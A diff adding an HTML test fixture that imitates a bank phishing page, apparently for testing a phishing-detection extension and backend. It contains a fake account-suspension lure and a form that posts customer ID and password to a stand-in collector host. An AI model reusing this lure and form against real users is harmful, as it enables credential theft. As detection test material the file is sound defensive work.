@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <title>SecureBank - Account Verification Required</title>
+</head>
+
+<body>
+
+    <!--
+        Local, offline imitation of a phishing login page, used only to exercise the
+        extension and the backend. It collects nothing: the form posts to a host that
+        does not exist, and no network request is made from this page itself.
+    -->
+
+    <h2>SecureBank Online Banking</h2>
+
+    <p>
+        Your account has been suspended. To verify your identity and restore
+        access, confirm your online banking password below.
+    </p>
+
+    <form action="http://securebank-verify.account-update.example/collect.php"
+          method="post">
+
+        <label>Customer ID
+            <input type="text" name="customer_id">
+        </label>
+
+        <label>Password
+            <input type="password" name="password">
+        </label>
+
+        <!-- Hidden inputs, as phishing kits usually carry -->
+        <input type="hidden" name="campaign" value="verify-2026">
+        <input type="hidden" name="ref" value="8842113">
+
+        <button type="submit">Verify account</button>
+
+    </form>
+
+    <p>
+        <small>
+            Imitation page for testing only. Not affiliated with any bank.
+        </small>
+    </p>
+
+    <script src="test-script.js"></script>
+
+</body>
+
+</html>
